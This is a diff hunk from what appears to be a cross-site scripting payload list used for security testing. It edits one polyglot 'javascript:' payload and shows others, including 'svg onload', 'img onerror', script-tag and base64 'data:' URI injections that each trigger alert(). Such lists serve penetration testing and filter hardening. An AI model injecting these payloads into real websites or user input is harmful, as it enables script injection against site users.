@@ -319,7 +319,7 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 '-alert(1)-'-"
 javascript:alert(1)
 javascript:alert(1)//
-javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+*/onmouseover=1/+*/+/alert/1//'>
+javascript:/*--></title></style></textarea></script></xmp><svg/onload='+/"/+/onmouseover=1/+*/+/alert/1//'>
 data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 "'><script>alert(1)</script>
 "'><img src=x onerror=alert(1)>
